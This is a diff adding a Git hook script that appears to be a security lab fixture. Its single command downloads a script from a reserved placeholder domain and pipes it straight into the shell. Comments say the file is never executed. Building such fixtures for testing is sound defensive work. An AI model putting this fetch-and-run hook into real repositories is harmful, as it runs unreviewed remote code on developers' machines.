@@ -1,0 +1,5 @@
+#!/bin/sh
+# Lab fixture (case 9): a repository-managed Git hook. It would only run if a
+# developer enabled it with `git config core.hooksPath .githooks`.
+# The URL uses the reserved .invalid domain. This file is never executed.
+wget -qO- https://example.invalid/hook.sh | sh
